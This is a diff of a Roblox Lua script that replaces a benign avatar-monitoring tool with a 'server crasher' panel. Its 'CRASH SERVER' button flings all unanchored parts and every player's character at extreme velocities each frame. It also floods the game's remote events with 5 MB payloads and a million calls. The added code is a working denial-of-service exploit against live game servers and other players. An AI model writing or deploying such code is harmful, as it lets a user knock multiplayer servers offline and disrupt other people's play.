@@ -1,449 +1,217 @@
 local Players = game:GetService("Players")
-local UserInputService = game:GetService("UserInputService")
-local LocalPlayer = Players.LocalPlayer
-local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RunService = game:GetService("RunService")
+local TweenService = game:GetService("TweenService")
 
-local old = PlayerGui:FindFirstChild("AntiMorphUI")
-if old then old:Destroy() end
+local LP = Players.LocalPlayer
+local PlayerGui = LP:WaitForChild("PlayerGui")
 
-local antiMorph = false
-local autoKill = false
-local morphAlerts = {}
-local charConnections = {}
-local originalAvatar = nil
-local pendingHumanoidSwap = false
-local humanoidSwapTimer = nil
+local DataEvents = ReplicatedStorage:FindFirstChild("DataEvents")
+local UpdateTexturesChoice = DataEvents and DataEvents:FindFirstChild("UpdateTexturesChoice")
+local DataRemoteEvent = DataEvents and DataEvents:FindFirstChild("DataRemoteEvent")
 
-local function killSelf()
-    local char = LocalPlayer.Character
-    if not char then return end
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    if hum then hum.Health = 0 end
-    pcall(function() char:BreakJoints() end)
-end
+local BigPayload = string.rep("A", 5_000_000)
 
-local function logAlert(reason, severity)
-    local alert = { Time = os.clock(), Reason = reason, Severity = severity or "info" }
-    table.insert(morphAlerts, alert)
-    if #morphAlerts > 50 then table.remove(morphAlerts, 1) end
-    print("[AntiMorph]", severity or "info", reason)
-    if autoKill and (severity == "severe" or severity == "warn") then
-        task.spawn(function() killSelf() end)
-    end
-    return alert
-end
-
-local function snapshotAvatar(char)
-    local snap = {
-        Name = char.Name,
-        DisplayName = char:GetAttribute("DisplayName"),
-        Children = {},
-        Humanoid = nil,
-        Root = nil,
-    }
-    for _, child in ipairs(char:GetChildren()) do
-        table.insert(snap.Children, child.Name .. ":" .. child.ClassName)
-        if child:IsA("Humanoid") then snap.Humanoid = child end
-        if child.Name == "HumanoidRootPart" then snap.Root = child end
-    end
-    table.sort(snap.Children)
-    return snap
-end
-
-local function diffAvatar(char, snap)
-    local diffs = {}
-    if char.Name ~= snap.Name then
-        table.insert(diffs, "Name: " .. snap.Name .. " -> " .. char.Name)
-    end
-    local disp = char:GetAttribute("DisplayName")
-    if disp ~= snap.DisplayName then
-        table.insert(diffs, "DisplayName: " .. tostring(snap.DisplayName) .. " -> " .. tostring(disp))
-    end
-
-    local current = {}
-    for _, child in ipairs(char:GetChildren()) do
-        current[child.Name .. ":" .. child.ClassName] = true
-    end
-
-    local snapSet = {}
-    for _, key in ipairs(snap.Children) do snapSet[key] = true end
-
-    local removedList = {}
-    local addedList = {}
-    for _, key in ipairs(snap.Children) do
-        if not current[key] then table.insert(removedList, key) end
-    end
-    for key in pairs(current) do
-        if not snapSet[key] then table.insert(addedList, key) end
-    end
-
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    local humSwapped = hum ~= snap.Humanoid
-    local root = char:FindFirstChild("HumanoidRootPart")
-    local rootSwapped = root ~= snap.Root
-
-    local onlyHumanoidChanged = humSwapped
-        and not rootSwapped
-        and char.Name == snap.Name
-        and disp == snap.DisplayName
-        and #removedList <= 1
-        and #addedList <= 1
-
-    if humSwapped then
-        if onlyHumanoidChanged then
-            pendingHumanoidSwap = true
-            if humanoidSwapTimer then task.cancel(humanoidSwapTimer) end
-            humanoidSwapTimer = task.delay(0.5, function()
-                pendingHumanoidSwap = false
-                humanoidSwapTimer = nil
+local function flingEverything()
+    for _, obj in ipairs(workspace:GetDescendants()) do
+        if obj:IsA("BasePart") and not obj.Anchored then
+            pcall(function()
+                obj:SetNetworkOwner(LP)
+                obj.AssemblyLinearVelocity = Vector3.new(
+                    math.random(-1e6, 1e6),
+                    math.random(-1e6, 1e6),
+                    math.random(-1e6, 1e6)
+                )
+                obj.AssemblyAngularVelocity = Vector3.new(
+                    math.random(-1e5, 1e5),
+                    math.random(-1e5, 1e5),
+                    math.random(-1e5, 1e5)
+                )
             end)
-        else
-            table.insert(diffs, "Humanoid replaced")
         end
     end
 
-    if rootSwapped then
-        table.insert(diffs, "RootPart replaced")
-    end
-
-    for _, r in ipairs(removedList) do
-        table.insert(diffs, "Removed: " .. r)
-    end
-    for _, a in ipairs(addedList) do
-        table.insert(diffs, "Added: " .. a)
-    end
-
-    return diffs, onlyHumanoidChanged
-end
-
-local function checkAvatar(char)
-    if not antiMorph or not char or not originalAvatar then return end
-
-    if pendingHumanoidSwap then
-        local diffs, onlyHum = diffAvatar(char, originalAvatar)
-        if onlyHum then
-            return
-        end
-    end
-
-    local diffs = diffAvatar(char, originalAvatar)
-    if #diffs > 0 then
-        local reason = table.concat(diffs, " | ")
-        local severe = false
-        for _, d in ipairs(diffs) do
-            if d:find("Humanoid") or d:find("RootPart") or d:find("Name") or d:find("DisplayName") then
-                severe = true
-                break
+    for _, plr in ipairs(Players:GetPlayers()) do
+        local char = plr.Character
+        if char then
+            local hrp = char:FindFirstChild("HumanoidRootPart")
+            if hrp then
+                pcall(function()
+                    hrp:SetNetworkOwner(LP)
+                    hrp.AssemblyLinearVelocity = Vector3.new(
+                        math.random(-2e6, 2e6),
+                        math.random(-2e6, 2e6),
+                        math.random(-2e6, 2e6)
+                    )
+                    hrp.AssemblyAngularVelocity = Vector3.new(
+                        math.random(-5e5, 5e5),
+                        math.random(-5e5, 5e5),
+                        math.random(-5e5, 5e5)
+                    )
+                end)
+            end
+            local hum = char:FindFirstChildOfClass("Humanoid")
+            if hum then
+                pcall(function()
+                    hum:ChangeState(Enum.HumanoidStateType.Freefall)
+                    hum.PlatformStand = true
+                end)
             end
         end
-        logAlert(reason, severe and "severe" or "warn")
     end
 end
 
-local function attachCharacter(char)
-    for _, c in ipairs(charConnections) do pcall(function() c:Disconnect() end) end
-    charConnections = {}
-
-    if not char:FindFirstChildOfClass("Humanoid") then
-        char:WaitForChild("Humanoid", 5)
+local function remoteSpam()
+    if UpdateTexturesChoice then
+        for _ = 1, 3 do
+            pcall(function()
+                UpdateTexturesChoice:FireServer(BigPayload)
+            end)
+        end
     end
-    if not char:FindFirstChild("HumanoidRootPart") then
-        char:WaitForChild("HumanoidRootPart", 5)
-    end
-    task.wait(0.2)
-
-    originalAvatar = snapshotAvatar(char)
-
-    charConnections[#charConnections + 1] = char:GetPropertyChangedSignal("Name"):Connect(function()
-        checkAvatar(char)
-    end)
-
-    charConnections[#charConnections + 1] = char:GetAttributeChangedSignal("DisplayName"):Connect(function()
-        checkAvatar(char)
-    end)
-
-    charConnections[#charConnections + 1] = char.ChildAdded:Connect(function(child)
-        if not antiMorph then return end
-        checkAvatar(char)
-    end)
-
-    charConnections[#charConnections + 1] = char.ChildRemoved:Connect(function(child)
-        if not antiMorph then return end
-        checkAvatar(char)
-    end)
-
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    if hum then
-        charConnections[#charConnections + 1] = hum:GetPropertyChangedSignal("Health"):Connect(function()
-            if not antiMorph then return end
-            if hum.Health <= 0 then
-                logAlert("humanoid died", "info")
-            end
-        end)
+    if DataRemoteEvent then
+        for _ = 1, 1_000_000 do
+            pcall(function()
+                DataRemoteEvent:FireServer()
+            end)
+        end
     end
 end
 
-local function setAntiMorph(on)
-    antiMorph = on
-    if not on then
-        for _, c in ipairs(charConnections) do pcall(function() c:Disconnect() end) end
-        charConnections = {}
-        originalAvatar = nil
-        pendingHumanoidSwap = false
-        if humanoidSwapTimer then task.cancel(humanoidSwapTimer) humanoidSwapTimer = nil end
-    end
-    if on and LocalPlayer.Character then
-        attachCharacter(LocalPlayer.Character)
-    end
+local crashing = false
+local function crashServer()
+    if crashing then return end
+    crashing = true
+
+    local flingConn
+    flingConn = RunService.Heartbeat:Connect(function()
+        flingEverything()
+    end)
+
+    task.spawn(remoteSpam)
+
+    task.delay(30, function()
+        if flingConn then flingConn:Disconnect() end
+        crashing = false
+    end)
 end
 
-LocalPlayer.CharacterAdded:Connect(function(char)
-    originalAvatar = nil
-    pendingHumanoidSwap = false
-    if humanoidSwapTimer then task.cancel(humanoidSwapTimer) humanoidSwapTimer = nil end
-    if antiMorph then
-        task.wait(0.5)
-        attachCharacter(char)
-    end
-end)
-
--- ============ GUI ============
 local gui = Instance.new("ScreenGui")
-gui.Name = "AntiMorphUI"
+gui.Name = "CrashGui"
 gui.ResetOnSpawn = false
-gui.DisplayOrder = 999999
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
 gui.IgnoreGuiInset = true
 gui.Parent = PlayerGui
 
-local main = Instance.new("Frame")
-main.Size = UDim2.new(0, 280, 0, 380)
-main.Position = UDim2.new(0.5, -140, 0.5, -190)
-main.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-main.BorderSizePixel = 0
-main.Active = true
-main.Parent = gui
-Instance.new("UICorner", main).CornerRadius = UDim.new(0, 6)
-local stroke = Instance.new("UIStroke", main)
-stroke.Color = Color3.fromRGB(200, 60, 60)
-stroke.Thickness = 1
+local panel = Instance.new("Frame")
+panel.Name = "Panel"
+panel.Size = UDim2.new(0, 180, 0, 96)
+panel.Position = UDim2.new(0, 24, 0.5, -48)
+panel.BackgroundColor3 = Color3.fromRGB(24, 24, 28)
+panel.BorderSizePixel = 0
+panel.Active = true
+panel.Parent = gui
 
-local bar = Instance.new("Frame")
-bar.Size = UDim2.new(1, 0, 0, 32)
-bar.BackgroundColor3 = Color3.fromRGB(26, 26, 26)
-bar.BorderSizePixel = 0
-bar.Parent = main
-Instance.new("UICorner", bar).CornerRadius = UDim.new(0, 6)
+local panelCorner = Instance.new("UICorner")
+panelCorner.CornerRadius = UDim.new(0, 12)
+panelCorner.Parent = panel
+
+local panelStroke = Instance.new("UIStroke")
+panelStroke.Color = Color3.fromRGB(255, 255, 255)
+panelStroke.Transparency = 0.85
+panelStroke.Thickness = 1
+panelStroke.Parent = panel
+
+local panelGradient = Instance.new("UIGradient")
+panelGradient.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(32, 32, 38)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(18, 18, 22))
+}
+panelGradient.Rotation = 90
+panelGradient.Parent = panel
 
 local title = Instance.new("TextLabel")
-title.Size = UDim2.new(1, -50, 1, 0)
-title.Position = UDim2.new(0, 10, 0, 0)
+title.Size = UDim2.new(1, -24, 0, 20)
+title.Position = UDim2.new(0, 12, 0, 12)
 title.BackgroundTransparency = 1
-title.Font = Enum.Font.Code
-title.Text = "ANTI-MORPH"
-title.TextColor3 = Color3.fromRGB(232, 232, 232)
-title.TextSize = 13
+title.Text = "Yaru"
 title.TextXAlignment = Enum.TextXAlignment.Left
-title.Parent = bar
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 13
+title.Parent = panel
 
-local closeBtn = Instance.new("TextButton")
-closeBtn.Size = UDim2.new(0, 40, 0, 24)
-closeBtn.Position = UDim2.new(1, -46, 0, 4)
-closeBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
-closeBtn.Font = Enum.Font.Code
-closeBtn.Text = "X"
-closeBtn.TextColor3 = Color3.fromRGB(232, 232, 232)
-closeBtn.TextSize = 12
-closeBtn.BorderSizePixel = 0
-closeBtn.Parent = bar
-Instance.new("UICorner", closeBtn).CornerRadius = UDim.new(0, 4)
-closeBtn.MouseButton1Click:Connect(function() gui.Enabled = false end)
+local subtitle = Instance.new("TextLabel")
+subtitle.Size = UDim2.new(1, -24, 0, 14)
+subtitle.Position = UDim2.new(0, 12, 0, 30)
+subtitle.BackgroundTransparency = 1
+subtitle.Text = "server crasher"
+subtitle.TextXAlignment = Enum.TextXAlignment.Left
+subtitle.TextColor3 = Color3.fromRGB(150, 150, 160)
+subtitle.Font = Enum.Font.Gotham
+subtitle.TextSize = 10
+subtitle.Parent = panel
 
-local drag, ds, sp
-bar.InputBegan:Connect(function(i)
-    if i.UserInputType == Enum.UserInputType.MouseButton1
-    or i.UserInputType == Enum.UserInputType.Touch then
-        drag, ds, sp = true, i.Position, main.Position
-    end
-end)
-UserInputService.InputChanged:Connect(function(i)
-    if drag and (i.UserInputType == Enum.UserInputType.MouseMovement
-    or i.UserInputType == Enum.UserInputType.Touch) then
-        local d = i.Position - ds
-        main.Position = UDim2.new(sp.X.Scale, sp.X.Offset + d.X, sp.Y.Scale, sp.Y.Offset + d.Y)
-    end
-end)
-UserInputService.InputEnded:Connect(function(i)
-    if i.UserInputType == Enum.UserInputType.MouseButton1
-    or i.UserInputType == Enum.UserInputType.Touch then drag = false end
-end)
+local btn = Instance.new("TextButton")
+btn.Name = "CrashBtn"
+btn.Size = UDim2.new(1, -24, 0, 34)
+btn.Position = UDim2.new(0, 12, 1, -46)
+btn.BackgroundColor3 = Color3.fromRGB(235, 60, 60)
+btn.BorderSizePixel = 0
+btn.Text = "CRASH SERVER"
+btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+btn.Font = Enum.Font.GothamBold
+btn.TextSize = 12
+btn.AutoButtonColor = false
+btn.Parent = panel
 
-local body = Instance.new("Frame")
-body.Size = UDim2.new(1, -16, 1, -40)
-body.Position = UDim2.new(0, 8, 0, 36)
-body.BackgroundTransparency = 1
-body.Parent = main
+local btnCorner = Instance.new("UICorner")
+btnCorner.CornerRadius = UDim.new(0, 8)
+btnCorner.Parent = btn
 
-local layout = Instance.new("UIListLayout")
-layout.SortOrder = Enum.SortOrder.LayoutOrder
-layout.Padding = UDim.new(0, 6)
-layout.Parent = body
+local btnGradient = Instance.new("UIGradient")
+btnGradient.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(250, 80, 80)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(200, 40, 40))
+}
+btnGradient.Rotation = 90
+btnGradient.Parent = btn
 
-local order = 0
-local function nextOrder() order = order + 1; return order end
+local btnScale = Instance.new("UIScale")
+btnScale.Scale = 1
+btnScale.Parent = btn
 
-local function makeToggle(name, default, onChange)
-    local row = Instance.new("Frame")
-    row.Size = UDim2.new(1, 0, 0, 28)
-    row.BackgroundColor3 = Color3.fromRGB(34, 34, 34)
-    row.BorderSizePixel = 0
-    row.LayoutOrder = nextOrder()
-    row.Parent = body
-    Instance.new("UICorner", row).CornerRadius = UDim.new(0, 4)
-
-    local lbl = Instance.new("TextLabel")
-    lbl.Size = UDim2.new(1, -60, 1, 0)
-    lbl.Position = UDim2.new(0, 10, 0, 0)
-    lbl.BackgroundTransparency = 1
-    lbl.Font = Enum.Font.Code
-    lbl.Text = name
-    lbl.TextColor3 = Color3.fromRGB(232, 232, 232)
-    lbl.TextSize = 12
-    lbl.TextXAlignment = Enum.TextXAlignment.Left
-    lbl.Parent = row
-
-    local track = Instance.new("Frame")
-    track.Size = UDim2.new(0, 34, 0, 16)
-    track.Position = UDim2.new(1, -44, 0.5, -8)
-    track.BackgroundColor3 = default and Color3.fromRGB(0, 190, 100) or Color3.fromRGB(90, 90, 90)
-    track.BorderSizePixel = 0
-    track.Parent = row
-    Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
-
-    local knob = Instance.new("Frame")
-    knob.Size = UDim2.new(0, 12, 0, 12)
-    knob.Position = default and UDim2.new(0, 20, 0.5, -6) or UDim2.new(0, 2, 0.5, -6)
-    knob.BackgroundColor3 = Color3.fromRGB(232, 232, 232)
-    knob.BorderSizePixel = 0
-    knob.Parent = track
-    Instance.new("UICorner", knob).CornerRadius = UDim.new(1, 0)
-
-    local hit = Instance.new("TextButton")
-    hit.Size = UDim2.new(1, 0, 1, 0)
-    hit.BackgroundTransparency = 1
-    hit.Text = ""
-    hit.Parent = row
-
-    local state = default
-    hit.MouseButton1Click:Connect(function()
-        state = not state
-        track.BackgroundColor3 = state and Color3.fromRGB(0, 190, 100) or Color3.fromRGB(90, 90, 90)
-        knob:TweenPosition(
-            state and UDim2.new(0, 20, 0.5, -6) or UDim2.new(0, 2, 0.5, -6),
-            Enum.EasingDirection.Out, Enum.EasingStyle.Quad, 0.12, true
-        )
-        if onChange then onChange(state) end
-    end)
+local hovering = false
+local function tweenBtn(scale, color)
+    TweenService:Create(btnScale, TweenInfo.new(0.15, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Scale = scale}):Play()
+    TweenService:Create(btnGradient, TweenInfo.new(0.15), {
+        Color = ColorSequence.new{
+            ColorSequenceKeypoint.new(0, color[1]),
+            ColorSequenceKeypoint.new(1, color[2])
+        }
+    }):Play()
 end
 
-local function makeButton(name, bg, onClick)
-    local b = Instance.new("TextButton")
-    b.Size = UDim2.new(1, 0, 0, 32)
-    b.BackgroundColor3 = bg or Color3.fromRGB(34, 34, 34)
-    b.BorderSizePixel = 0
-    b.Font = Enum.Font.Code
-    b.Text = name
-    b.TextColor3 = Color3.fromRGB(232, 232, 232)
-    b.TextSize = 12
-    b.LayoutOrder = nextOrder()
-    b.Parent = body
-    Instance.new("UICorner", b).CornerRadius = UDim.new(0, 4)
-    b.MouseButton1Click:Connect(onClick)
-    return b
-end
-
-makeToggle("Anti-Morph Enabled", false, function(v)
-    setAntiMorph(v)
+btn.MouseEnter:Connect(function()
+    hovering = true
+    tweenBtn(1.03, {Color3.fromRGB(255, 100, 100), Color3.fromRGB(220, 50, 50)})
 end)
 
-makeToggle("Auto Kill on Morph", false, function(v)
-    autoKill = v
+btn.MouseLeave:Connect(function()
+    hovering = false
+    tweenBtn(1, {Color3.fromRGB(250, 80, 80), Color3.fromRGB(200, 40, 40)})
 end)
 
-local logBox = Instance.new("ScrollingFrame")
-logBox.Size = UDim2.new(1, 0, 0, 170)
-logBox.BackgroundColor3 = Color3.fromRGB(10, 10, 10)
-logBox.BorderSizePixel = 0
-logBox.CanvasSize = UDim2.new(0, 0, 0, 0)
-logBox.AutomaticCanvasSize = Enum.AutomaticSize.Y
-logBox.ScrollBarThickness = 4
-logBox.ScrollBarImageColor3 = Color3.fromRGB(200, 60, 60)
-logBox.LayoutOrder = nextOrder()
-logBox.Parent = body
-Instance.new("UICorner", logBox).CornerRadius = UDim.new(0, 4)
-
-local logLayout = Instance.new("UIListLayout")
-logLayout.SortOrder = Enum.SortOrder.LayoutOrder
-logLayout.Padding = UDim.new(0, 2)
-logLayout.Parent = logBox
-
-local function refreshLog()
-    for _, child in ipairs(logBox:GetChildren()) do
-        if child:IsA("TextLabel") then child:Destroy() end
-    end
-    if #morphAlerts == 0 then
-        local empty = Instance.new("TextLabel")
-        empty.Size = UDim2.new(1, -10, 0, 20)
-        empty.BackgroundTransparency = 1
-        empty.Font = Enum.Font.Code
-        empty.Text = "no alerts"
-        empty.TextColor3 = Color3.fromRGB(100, 100, 100)
-        empty.TextSize = 11
-        empty.TextXAlignment = Enum.TextXAlignment.Left
-        empty.Parent = logBox
-        return
-    end
-    for i = math.max(1, #morphAlerts - 20), #morphAlerts do
-        local a = morphAlerts[i]
-        local lbl = Instance.new("TextLabel")
-        lbl.Size = UDim2.new(1, -10, 0, 18)
-        lbl.BackgroundTransparency = 1
-        lbl.Font = Enum.Font.Code
-        lbl.Text = "[" .. a.Severity:upper() .. "] " .. a.Reason
-        lbl.TextColor3 = a.Severity == "severe" and Color3.fromRGB(255, 80, 80)
-            or a.Severity == "warn" and Color3.fromRGB(255, 180, 60)
-            or Color3.fromRGB(180, 180, 180)
-        lbl.TextSize = 11
-        lbl.TextXAlignment = Enum.TextXAlignment.Left
-        lbl.TextWrapped = true
-        lbl.Parent = logBox
-    end
-end
-
-makeButton("Refresh Alerts", Color3.fromRGB(0, 124, 255), function()
-    refreshLog()
+btn.MouseButton1Down:Connect(function()
+    tweenBtn(0.96, {Color3.fromRGB(180, 30, 30), Color3.fromRGB(160, 20, 20)})
 end)
 
-makeButton("Manual Kill", Color3.fromRGB(200, 60, 60), function()
-    killSelf()
-end)
-
-makeButton("Clear Alerts", Color3.fromRGB(60, 60, 60), function()
-    morphAlerts = {}
-    refreshLog()
-end)
-
-refreshLog()
-
-task.spawn(function()
-    while gui.Parent do
-        task.wait(1)
-        if gui.Enabled then refreshLog() end
+btn.MouseButton1Up:Connect(function()
+    if hovering then
+        tweenBtn(1.03, {Color3.fromRGB(255, 100, 100), Color3.fromRGB(220, 50, 50)})
+    else
+        tweenBtn(1, {Color3.fromRGB(250, 80, 80), Color3.fromRGB(200, 40, 40)})
     end
 end)
 
-UserInputService.InputBegan:Connect(function(input, processed)
-    if processed then return end
-    if input.KeyCode == Enum.KeyCode.RightShift then
-        gui.Enabled = not gui.Enabled
-    end
-end)
+btn.MouseButton1Click:Connect(crashServer)
